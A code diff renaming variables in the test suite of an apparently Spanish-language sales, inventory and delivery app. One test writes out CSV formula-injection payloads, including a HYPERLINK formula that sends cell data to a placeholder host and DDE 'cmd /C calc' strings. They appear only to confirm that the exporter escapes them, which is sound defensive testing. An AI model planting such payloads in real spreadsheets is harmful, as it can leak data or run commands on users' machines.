@@ -8,13 +8,13 @@
 var fs = require("fs"),
   path = require("path"),
   vm = require("vm");
-var RAIZ = path.join(__dirname, "..");
+var ROOT = path.join(__dirname, "..");
 
 var ok = 0,
-  mal = 0,
-  cola = [];
-function prueba(nombre, fn) {
-  cola.push([nombre, fn]);
+  bad = 0,
+  queue = [];
+function prueba(name, fn) {
+  queue.push([name, fn]);
 }
 function igual(a, b, m) {
   if (JSON.stringify(a) !== JSON.stringify(b))
@@ -23,18 +23,18 @@ function igual(a, b, m) {
 function cierto(c, m) {
   if (!c) throw new Error(m || "condición falsa");
 }
-function lanza(fn, texto) {
+function lanza(fn, text) {
   try {
     fn();
   } catch (e) {
-    if (texto && e.message.indexOf(texto) < 0) throw new Error("error distinto: " + e.message);
+    if (text && e.message.indexOf(text) < 0) throw new Error("error distinto: " + e.message);
     return;
   }
   throw new Error("no lanzó error");
 }
 
 /** Crea un "navegador" nuevo con los scripts cargados. semillaMod(semilla) permite cambiar la semilla. */
-function nuevoContexto(semillaMod) {
+function nuevoContexto(seedMod) {
   var ctx = {
     console: console,
     setTimeout: setTimeout,
@@ -49,31 +49,31 @@ function nuevoContexto(semillaMod) {
   vm.createContext(ctx);
   require("./ayuda_i18n").preparar(ctx);
   ["public/js/02-util.js", "pruebas/datos-prueba/00-datos-semilla.js"].forEach(function (f) {
-    vm.runInContext(fs.readFileSync(path.join(RAIZ, f), "utf8"), ctx, { filename: f });
+    vm.runInContext(fs.readFileSync(path.join(ROOT, f), "utf8"), ctx, { filename: f });
   });
-  if (semillaMod) semillaMod(ctx.LP.semilla);
-  vm.runInContext(fs.readFileSync(path.join(RAIZ, "public/js/01-almacen.js"), "utf8"), ctx, {
+  if (seedMod) seedMod(ctx.LP.semilla);
+  vm.runInContext(fs.readFileSync(path.join(ROOT, "public/js/01-almacen.js"), "utf8"), ctx, {
     filename: "01-almacen.js",
   });
   return ctx.LP;
 }
 /** Primera variante con precio cuyo producto se llama así. */
-function varDe(LP, nombre) {
+function varDe(LP, name) {
   var p = LP.datos.productos().filter(function (x) {
-    return x.nombre === nombre;
+    return x.nombre === name;
   })[0];
   var v = p.variantes.filter(function (x) {
     return !x.sinPrecio && x.precio > 0;
   })[0];
   return { p: p, v: v };
 }
-function linea(LP, x, cajas, precio) {
+function line(LP, x, boxes, price) {
   return {
     productoId: x.p.id,
     varianteId: x.v.id,
     descripcion: LP.datos.descripcion(x.p, x.v),
-    cajas: cajas,
-    precio: precio !== undefined ? precio : x.v.precio,
+    cajas: boxes,
+    precio: price !== undefined ? price : x.v.precio,
     unidades: x.v.unidades,
     oz: x.v.oz,
     aplicaSodaTax: x.p.aplicaSodaTax,
@@ -143,13 +143,13 @@ prueba("formatoTelefono() y búsqueda sin acentos", function () {
 });
 prueba("CSV: escribir y leer con comas, comillas y saltos", function () {
   var U = nuevoContexto().util;
-  var filas = [
+  var rows = [
     ["Nombre", "Dirección"],
     ['Pizza "Sol", Inc', "100 Main St\nPiso 2"],
     ["Á", ""],
   ];
-  var txt = U.escribirCSV(filas);
-  igual(U.leerCSV(txt), filas);
+  var txt = U.escribirCSV(rows);
+  igual(U.leerCSV(txt), rows);
   igual(U.leerCSV("a;b\n1;2"), [
     ["a", "b"],
     ["1", "2"],
@@ -158,23 +158,23 @@ prueba("CSV: escribir y leer con comas, comillas y saltos", function () {
 
 prueba("CSV: una celda que empieza con = + - @ no se ejecuta como fórmula (seguridad, 23 nov)", function () {
   var U = nuevoContexto().util;
-  function celda(v) {
+  function cell(v) {
     return U.leerCSV(U.escribirCSV([["x"], [v]]))[1][0];
   }
-  igual(celda('=HYPERLINK("http://x.example/?"&A1,"clic")'), '\'=HYPERLINK("http://x.example/?"&A1,"clic")');
-  igual(celda("+cmd|' /C calc'!A0"), "'+cmd|' /C calc'!A0");
-  igual(celda("-2+3+cmd|' /C calc'!A0"), "'-2+3+cmd|' /C calc'!A0");
-  igual(celda("@SUM(1+1)*cmd|' /C calc'!A0"), "'@SUM(1+1)*cmd|' /C calc'!A0");
-  igual(celda("\t=1+1"), "'\t=1+1");
+  igual(cell('=HYPERLINK("http://x.example/?"&A1,"clic")'), '\'=HYPERLINK("http://x.example/?"&A1,"clic")');
+  igual(cell("+cmd|' /C calc'!A0"), "'+cmd|' /C calc'!A0");
+  igual(cell("-2+3+cmd|' /C calc'!A0"), "'-2+3+cmd|' /C calc'!A0");
+  igual(cell("@SUM(1+1)*cmd|' /C calc'!A0"), "'@SUM(1+1)*cmd|' /C calc'!A0");
+  igual(cell("\t=1+1"), "'\t=1+1");
   // lo normal no cambia: números, negativos, teléfonos con +, texto con = en medio
-  igual(celda("-5"), "-5");
-  igual(celda("-12.50"), "-12.50");
-  igual(celda("+1 555-010-0100"), "+1 555-010-0100");
-  igual(celda("(215) 555-0142"), "(215) 555-0142");
-  igual(celda("Pizza = rica"), "Pizza = rica");
-  igual(celda("Café -Sol"), "Café -Sol");
-  igual(celda(1234), "1234");
-  igual(celda(-3), "-3");
+  igual(cell("-5"), "-5");
+  igual(cell("-12.50"), "-12.50");
+  igual(cell("+1 555-010-0100"), "+1 555-010-0100");
+  igual(cell("(215) 555-0142"), "(215) 555-0142");
+  igual(cell("Pizza = rica"), "Pizza = rica");
+  igual(cell("Café -Sol"), "Café -Sol");
+  igual(cell(1234), "1234");
+  igual(cell(-3), "-3");
   igual(U.escribirCSV([[null, "a"]]).replace("\ufeff", ""), ",a");
 });
 
@@ -247,7 +247,7 @@ prueba("Venta: ticket 25370 → 25371, invoice, inventario y pago parcial", func
     // (cambio de diseño) solo avisa negativo si la variante ya tuvo inventario cargado: se carga 1 caja de Takis
     D.recibirMercancia([{ varianteId: takis.v.id, cajas: 1 }], "");
     var r1 = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 10), linea(LP, takis, 3)] },
+      { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 10), line(LP, takis, 3)] },
       { metodo: "Efectivo", recibido: 10000 }
     );
     igual(r1.venta.ticket, 25370);
@@ -260,7 +260,7 @@ prueba("Venta: ticket 25370 → 25371, invoice, inventario y pago parcial", func
     igual(D.saldoVenta(r1.venta), r1.venta.total - 10000);
     igual(D.estadoPago(r1.venta), "Parcial");
     var r2 = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1001", lineas: [linea(LP, coca, 1)] },
+      { tipo: "venta", clienteId: "CL-1001", lineas: [line(LP, coca, 1)] },
       { metodo: "Crédito", recibido: 0 }
     );
     igual(r2.venta.ticket, 25371);
@@ -275,7 +275,7 @@ prueba("Efectivo de más: pago = total, guarda recibido y cambio", function () {
   return D.iniciar().then(function () {
     var coca = varDe(LP, "Coca-Cola");
     var r = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 1, 1619)] },
+      { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 1, 1619)] },
       { metodo: "Efectivo", recibido: 2000 }
     );
     igual(r.pago.monto, 1619);
@@ -289,14 +289,14 @@ prueba("Cotización: COT-0001, sin ticket, sin inventario ni saldo", function ()
     D = LP.datos;
   return D.iniciar().then(function () {
     var coca = varDe(LP, "Coca-Cola");
-    var r = D.registrarVenta({ tipo: "cotizacion", clienteId: "CL-1000", lineas: [linea(LP, coca, 5)] }, null);
+    var r = D.registrarVenta({ tipo: "cotizacion", clienteId: "CL-1000", lineas: [line(LP, coca, 5)] }, null);
     igual(r.venta.ticket, null);
     igual(r.venta.cotizacion, "COT-0001");
     igual(coca.v.existencias, 0);
     igual(D.saldoCliente("CL-1000"), 0);
     igual(D.config().numeracion.proximoTicket, 25370);
     var v = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 5)], deCotizacionId: r.venta.id },
+      { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 5)], deCotizacionId: r.venta.id },
       { metodo: "Crédito" }
     );
     igual(v.venta.ticket, 25370);
@@ -310,7 +310,7 @@ prueba("Anular: devuelve inventario, el número no se reutiliza", function () {
     var coca = varDe(LP, "Coca-Cola");
     D.recibirMercancia([{ varianteId: coca.v.id, cajas: 20 }], "");
     var r = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 8)] },
+      { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 8)] },
       { metodo: "Crédito" }
     );
     igual(coca.v.existencias, 12);
@@ -319,14 +319,14 @@ prueba("Anular: devuelve inventario, el número no se reutiliza", function () {
     igual(D.saldoVenta(D.venta(r.venta.id)), 0);
     igual(D.saldoCliente("CL-1000"), 0);
     var r2 = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 1)] },
+      { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 1)] },
       { metodo: "Crédito" }
     );
     igual(r2.venta.ticket, 25371, "no reutiliza 25370");
     // Aunque alguien baje el próximo ticket, nunca se repite
     D.config().numeracion.proximoTicket = 100;
     var r3 = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 1)] },
+      { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 1)] },
       { metodo: "Crédito" }
     );
     igual(r3.venta.ticket, 25372);
@@ -338,12 +338,12 @@ prueba("Pagos: se aplican a los tickets más viejos primero; no excede sin 'a fa
   return D.iniciar().then(function () {
     var coca = varDe(LP, "Coca-Cola");
     var a = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1002", lineas: [linea(LP, coca, 1, 10000)] },
+      { tipo: "venta", clienteId: "CL-1002", lineas: [line(LP, coca, 1, 10000)] },
       { metodo: "Crédito" }
     ).venta;
     a.fecha = "2026-01-01T12:00:00.000Z";
     var b = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1002", lineas: [linea(LP, coca, 1, 5000)] },
+      { tipo: "venta", clienteId: "CL-1002", lineas: [line(LP, coca, 1, 5000)] },
       { metodo: "Crédito" }
     ).venta;
     igual(D.saldoCliente("CL-1002"), 15000);
@@ -381,12 +381,12 @@ prueba("Edición de venta: mantiene número, corrige inventario", function () {
     var coca = varDe(LP, "Coca-Cola");
     D.recibirMercancia([{ varianteId: coca.v.id, cajas: 30 }], "");
     var r = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 10)] },
+      { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 10)] },
       { metodo: "Crédito" }
     );
     cierto(D.sePuedeEditar(r.venta));
     var e = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 4)], editandoId: r.venta.id },
+      { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 4)], editandoId: r.venta.id },
       { metodo: "Crédito" }
     );
     igual(e.venta.ticket, r.venta.ticket);
@@ -425,13 +425,13 @@ prueba("Entregas: camión sugerido, orden de paradas, zona que no sale", functio
     igual(D.proximoRepartoZona("New Jersey", "2026-11-12"), "2026-11-17");
     var f = "2026-11-16";
     var a = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 30)], entrega: { fecha: f, camionId: "CAM-1" } },
+      { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 30)], entrega: { fecha: f, camionId: "CAM-1" } },
       { metodo: "Crédito" }
     ).venta;
     // otro cliente de la misma zona (Norte) → mismo camión sugerido
     igual(D.sugerirCamion(f, "Norte"), "CAM-1");
     var b = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1001", lineas: [linea(LP, coca, 20)], entrega: { fecha: f, camionId: "CAM-1" } },
+      { tipo: "venta", clienteId: "CL-1001", lineas: [line(LP, coca, 20)], entrega: { fecha: f, camionId: "CAM-1" } },
       { metodo: "Crédito" }
     ).venta;
     igual(
@@ -463,7 +463,7 @@ prueba("Exportar → importar (reemplazar y combinar) conserva todo", function (
   return D.iniciar().then(function () {
     var coca = varDe(LP, "Coca-Cola");
     D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 3)] },
+      { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 3)] },
       { metodo: "Efectivo", recibido: 1000 }
     );
     var json = JSON.parse(JSON.stringify(D.exportarTodo()));
@@ -510,13 +510,13 @@ prueba(
         variante: prod.variantes[0].id,
         unidades: 1,
       });
-      var texto = JSON.stringify(D.exportarTodo());
-      cierto(!/"remot[oa]"/.test(texto), "ni remoto ni remota en el archivo");
+      var text = JSON.stringify(D.exportarTodo());
+      cierto(!/"remot[oa]"/.test(text), "ni remoto ni remota en el archivo");
       cierto(
         cli.remoto && prod.remoto && prod.variantes[0].remota && prod.variantes[0].remoto,
         "los objetos vivos conservan lo suyo"
       );
-      var json = JSON.parse(texto);
+      var json = JSON.parse(text);
       igual(json.datos.clientes.length, D.clientes().length);
       igual(json.datos.clientes[0].nombre, cli.nombre, "el resto de los campos sigue igual");
       var LP2 = nuevoContexto(),
@@ -533,13 +533,13 @@ prueba("Demo: cargar y borrar deja existencias y numeración como estaban", func
   var LP = nuevoContexto(),
     D = LP.datos;
   return D.iniciar().then(function () {
-    var antes = JSON.stringify(D.productos());
+    var before = JSON.stringify(D.productos());
     cierto(D.cargarDemo());
     cierto(D.ventas().length === 6 && D.pagos().length === 3, "6 ventas, 3 pagos");
     igual(D.config().numeracion.proximoTicket, 25370);
     D.borrarDemo();
     igual(D.ventas().length, 0);
-    igual(JSON.stringify(D.productos()), antes);
+    igual(JSON.stringify(D.productos()), before);
   });
 });
 
@@ -594,7 +594,7 @@ prueba("Precio especial por cliente: precioPara() y la venta lo usa", function (
     igual(D.precioPara("CL-1003", coca.v.id), { precio: 1500, especial: true });
     igual(D.precioPara("CL-1000", coca.v.id), { precio: coca.v.precio, especial: false });
     var r = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1003", lineas: [linea(LP, coca, 2, D.precioPara("CL-1003", coca.v.id).precio)] },
+      { tipo: "venta", clienteId: "CL-1003", lineas: [line(LP, coca, 2, D.precioPara("CL-1003", coca.v.id).precio)] },
       { metodo: "Crédito" }
     );
     igual(r.venta.total, 3000);
@@ -606,7 +606,7 @@ prueba("Numeración: recibos correlativos y no bajan del último usado", functio
     D = LP.datos;
   return D.iniciar().then(function () {
     var coca = varDe(LP, "Coca-Cola");
-    D.registrarVenta({ tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 5)] }, { metodo: "Crédito" });
+    D.registrarVenta({ tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 5)] }, { metodo: "Crédito" });
     var p1 = D.registrarPago({ clienteId: "CL-1000", monto: 100, metodo: "Efectivo" });
     D.config().numeracion.proximoRecibo = 1;
     var p2 = D.registrarPago({ clienteId: "CL-1000", monto: 100, metodo: "Efectivo" });
@@ -614,7 +614,7 @@ prueba("Numeración: recibos correlativos y no bajan del último usado", functio
     var tickets = [];
     for (var i = 0; i < 5; i++)
       tickets.push(
-        D.registrarVenta({ tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 1)] }, { metodo: "Crédito" })
+        D.registrarVenta({ tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 1)] }, { metodo: "Crédito" })
           .venta.ticket
       );
     igual(tickets, [25371, 25372, 25373, 25374, 25375], "correlativos sin saltos");
@@ -628,7 +628,7 @@ prueba(
     return D.iniciar().then(function () {
       var coca = varDe(LP, "Coca-Cola");
       var v = D.registrarVenta(
-        { tipo: "venta", clienteId: "CL-1004", lineas: [linea(LP, coca, 1, 5000)] },
+        { tipo: "venta", clienteId: "CL-1004", lineas: [line(LP, coca, 1, 5000)] },
         { metodo: "Crédito" }
       ).venta;
       igual(D.estadoPago(v), "Pendiente");
@@ -645,7 +645,7 @@ prueba(
       D.anularPago(a.id);
       igual(D.estadoPago(v), "Pendiente");
       var w = D.registrarVenta(
-        { tipo: "venta", clienteId: "CL-1004", lineas: [linea(LP, coca, 1, 7000)] },
+        { tipo: "venta", clienteId: "CL-1004", lineas: [line(LP, coca, 1, 7000)] },
         { metodo: "Crédito" }
       ).venta;
       D.anularVenta(w.id, "error");
@@ -666,16 +666,16 @@ prueba("Inventario: entrada suma, venta resta, movimientos registrados con tipo"
       "Proveedor Ejemplo, carrito #9"
     );
     igual(coca.v.existencias, 20);
-    D.registrarVenta({ tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, coca, 6)] }, { metodo: "Crédito" });
+    D.registrarVenta({ tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, coca, 6)] }, { metodo: "Crédito" });
     igual(coca.v.existencias, 14);
-    var tipos = D.movimientos()
+    var types = D.movimientos()
       .filter(function (m) {
         return m.varianteId === coca.v.id;
       })
       .map(function (m) {
         return m.tipo + ":" + m.cajas;
       });
-    igual(tipos, ["entrada:15", "entrada:5", "venta:-6"]);
+    igual(types, ["entrada:15", "entrada:5", "venta:-6"]);
   });
 });
 
@@ -688,7 +688,7 @@ prueba(
       var pepsi = varDe(LP, "Pepsi");
       igual(D.estadoStock(pepsi.v), "sincargar");
       var r = D.registrarVenta(
-        { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, pepsi, 4)] },
+        { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, pepsi, 4)] },
         { metodo: "Crédito" }
       );
       igual(r.avisos.length, 0, "sin aviso si nunca se cargó");
@@ -697,22 +697,22 @@ prueba(
       igual(D.estadoStock(pepsi.v), "agotado");
       igual(D.faltantes().length, 1);
       D.config().controlarInventario = false;
-      var antes = pepsi.v.existencias,
-        movs = D.movimientos().length;
+      var before = pepsi.v.existencias,
+        moves = D.movimientos().length;
       var r2 = D.registrarVenta(
-        { tipo: "venta", clienteId: "CL-1000", lineas: [linea(LP, pepsi, 5)] },
+        { tipo: "venta", clienteId: "CL-1000", lineas: [line(LP, pepsi, 5)] },
         { metodo: "Crédito" }
       );
-      igual(pepsi.v.existencias, antes);
-      igual(D.movimientos().length, movs);
+      igual(pepsi.v.existencias, before);
+      igual(D.movimientos().length, moves);
       igual(r2.venta.inventarioDescontado, false);
       igual(D.estadoStock(pepsi.v), "apagado");
       igual(D.faltantes().length, 0);
       D.config().controlarInventario = true;
       D.anularVenta(r2.venta.id);
-      igual(pepsi.v.existencias, antes, "no devuelve lo que no se descontó");
+      igual(pepsi.v.existencias, before, "no devuelve lo que no se descontó");
       D.anularVenta(r.venta.id);
-      igual(pepsi.v.existencias, antes + 4, "sí devuelve lo descontado");
+      igual(pepsi.v.existencias, before + 4, "sí devuelve lo descontado");
     });
   }
 );
@@ -722,12 +722,12 @@ prueba("aplicarAFavor(): el pago de un ticket anulado se aplica al ticket abiert
   return D.iniciar().then(function () {
     var c = varDe(LP, "Coca-Cola");
     var a = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1003", lineas: [linea(LP, c, 1, 5000)] },
+      { tipo: "venta", clienteId: "CL-1003", lineas: [line(LP, c, 1, 5000)] },
       { metodo: "Efectivo", recibido: 2000 }
     ).venta;
     D.anularVenta(a.id);
     var b = D.registrarVenta(
-      { tipo: "venta", clienteId: "CL-1003", lineas: [linea(LP, c, 1, 7000)] },
+      { tipo: "venta", clienteId: "CL-1003", lineas: [line(LP, c, 1, 7000)] },
       { metodo: "Crédito" }
     ).venta;
     igual(D.aFavorCliente("CL-1003"), 2000);
@@ -746,25 +746,25 @@ prueba("plural()", function () {
 });
 
 /* ---------------- Ejecutar ---------------- */
-(function siguiente(i) {
-  if (i >= cola.length) {
-    console.log("\n" + ok + " ✓   " + mal + " ✗");
-    process.exit(mal ? 1 : 0);
+(function next(i) {
+  if (i >= queue.length) {
+    console.log("\n" + ok + " ✓   " + bad + " ✗");
+    process.exit(bad ? 1 : 0);
   }
-  var nombre = cola[i][0];
+  var name = queue[i][0];
   Promise.resolve()
-    .then(cola[i][1])
+    .then(queue[i][1])
     .then(
       function () {
         ok++;
-        console.log("✓ " + nombre);
+        console.log("✓ " + name);
       },
       function (e) {
-        mal++;
-        console.log("✗ " + nombre + "\n    → " + (e && e.message));
+        bad++;
+        console.log("✗ " + name + "\n    → " + (e && e.message));
       }
     )
     .then(function () {
-      siguiente(i + 1);
+      next(i + 1);
     });
 })(0);
